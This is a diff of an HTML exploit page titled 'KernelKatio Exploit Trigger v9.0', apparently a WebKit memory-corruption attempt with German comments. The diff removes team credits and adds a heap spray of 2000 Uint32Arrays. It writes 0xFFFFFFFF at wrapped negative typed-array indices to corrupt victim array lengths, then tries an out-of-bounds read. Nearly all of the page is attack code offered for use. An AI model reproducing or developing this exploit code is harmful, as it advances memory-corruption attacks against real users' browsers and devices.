@@ -3,46 +3,18 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>KernelKatio WebKit Exploit v8.1 (Team Edition)</title>
+    <title>KernelKatio Exploit Trigger v9.0 (The Trigger)</title>
     <style>
-        body { background-color: #000; color: #0f0; font-family: monospace; padding: 20px; margin: 0; display: flex; flex-direction: column; min-height: 100vh; }
+        body { background-color: #000; color: #0f0; font-family: monospace; padding: 20px; }
         #status { margin-top: 10px; font-size: 1.2em; color: #ff0; }
-        #log { border: 1px solid #00ff00; padding: 10px; min-height: 300px; white-space: pre-wrap; font-size: 12px; flex-grow: 1; }
+        #log { border: 1px solid #00ff00; padding: 10px; min-height: 300px; white-space: pre-wrap; font-size: 12px; }
         .highlight { color: #f00; font-weight: bold; }
-        
-        /* Das ist der Bereich für das Team-Credit */
-        #credits {
-            margin-top: 20px;
-            text-align: center;
-            color: #888;
-            font-size: 14px;
-            border-top: 1px dashed #333;
-            padding-top: 10px;
-            padding-bottom: 20px;
-        }
-        #credits span {
-            color: #f0f;
-            font-weight: bold;
-        }
     </style>
-    <!-- 
-        ==================================================
-        SPECIAL THANKS TO:
-        - Dr. Senior (For the Kernel/Offset research)
-        - BreadJS (For the incredible Heap Walk tool)
-        - The whole KernelKatio Team
-        ================================================== 
-    -->
 </head>
 <body onload="init()">
-    <h1 style="color: #f00;">KernelKatio Exploit Trigger v8.1</h1>
+    <h1 style="color: #f00;">KernelKatio Exploit Trigger v9.0</h1>
     <div id="status">Status: Initialization...</div>
     <div id="log">System Log initialized...</div>
-
-    <!-- Der sichtbare Credit-Bereich unten -->
-    <div id="credits">
-        ❤️ Built by <span>KernelKatio</span> | Special thanks to <span>Dr. Senior</span> & <span>BreadJS</span> ❤️
-    </div>
 
     <script>
         const logBox = document.getElementById("log");
@@ -60,48 +32,68 @@
         }
 
         function init() {
-            // Loggt die Credits direkt in die Konsole
-            console.log("%c🚀 CREDITS: KernelKatio, Dr. Senior, BreadJS 🚀", "color: #f0f; font-size: 16px; font-weight: bold;");
-            
             const urlParams = new URLSearchParams(window.location.search);
             const sizeParam = urlParams.get('size');
             const TARGET_SIZE = sizeParam ? parseInt(sizeParam) : 4096; 
             
             statusEl.textContent = `Status: Testing with Size: ${TARGET_SIZE}`;
-            uiLog(`--- TARGETED OVERWRITE v8.1 (Size: ${TARGET_SIZE}) ---`);
+            uiLog(`--- THE TRIGGER v9.0 (Size: ${TARGET_SIZE}) ---`);
 
             try {
+                // 1. Wir erstellen Opfer-Arrays (Uint32Array). 
+                // Diese haben ihre Header (Länge) in der Nähe ihrer Daten.
+                let numElements = TARGET_SIZE / 4;
+                let victims = [];
+                for (let i = 0; i < 2000; i++) {
+                    victims.push(new Uint32Array(numElements));
+                }
+                uiLog(`Phase 1: Sprayed 2000 Uint32Arrays of size ${TARGET_SIZE}.`);
+
+                // 2. Der verwundbare Buffer (ArrayBuffer)
                 let vulnBuffer = new ArrayBuffer(TARGET_SIZE);
                 let vulnView32 = new Uint32Array(vulnBuffer);
                 
-                uiLog("Phase 1: Allocating and preparing targets...");
+                uiLog("Phase 2: Triggering backward overflow to corrupt lengths...");
 
-                let targetElements = [1, 5, 8, 18];
+                let corrupted = false;
 
-                uiLog("Phase 2: Overwriting specific pointers with 0x41414141...");
-
-                for (let i = 0; i < targetElements.length; i++) {
-                    let elemOffset = targetElements[i];
-                    let hugeIndex = 0xFFFFFFFF - (elemOffset - 1);
-                    
-                    uiLog(`Targeting offset -${elemOffset * 4} bytes...`);
+                // 3. Overflow: Wir schreiben 0xFFFFFFFF (riesige Länge) rückwärts
+                for (let offset = 1; offset <= 1024; offset++) {
+                    let hugeIndex = 0xFFFFFFFF - (offset - 1);
                     
                     try {
-                        vulnView32[hugeIndex] = 0x41414141; 
-                        uiLog(`Successfully wrote to -${elemOffset * 4} bytes.`);
+                        vulnView32[hugeIndex] = 0xFFFFFFFF; 
                     } catch (e) {
-                        uiLog(`Write blocked at -${elemOffset * 4} bytes: ${e.message}`, true);
+                        break; // Wenn es blockiert, hören wir auf
                     }
+
+                    // 4. Check: Haben wir die Länge eines Opfers getroffen?
+                    for (let i = 0; i < victims.length; i++) {
+                        let len = victims[i].length;
+                        
+                        if (len !== numElements) {
+                            uiLog(`!!! [LENGTH-CORRUPTED] !!!`, true);
+                            uiLog(`Hit at -${offset * 4} bytes. Array ${i} length is now: ${len}`, true);
+                            corrupted = true;
+                            
+                            // JETZT DEN TRIGGER AUSLÖSEN: Wir versuchen, über die neue Länge zu lesen
+                            uiLog(`Attempting OOB Read to trigger crash...`, true);
+                            try {
+                                let oobRead = victims[i][0x1000]; // Lese weit außerhalb
+                                uiLog(`Read succeeded! Value: 0x${oobRead.toString(16)}`, true);
+                            } catch (e) {
+                                uiLog(`OOB Read threw: ${e.message}`, true);
+                            }
+                            break;
+                        }
+                    }
+                    if (corrupted) break;
                 }
 
-                uiLog("Phase 3: Write complete. Triggering garbage collection...", true);
-                
-                for (let i = 0; i < 5; i++) {
-                    let temp = new ArrayBuffer(1024 * 1024);
+                if (!corrupted) {
+                    uiLog(`No corruption detected at size ${TARGET_SIZE}.`, true);
+                    statusEl.textContent = `Status: Failed at size ${TARGET_SIZE}.`;
                 }
-
-                uiLog(`No crash triggered. The pointers were not immediately critical.`, true);
-                statusEl.textContent = `Status: Survived targeted overwrite at size ${TARGET_SIZE}.`;
 
             } catch (e) {
                 const errMsg = (e && e.message) ? e.message : String(e);
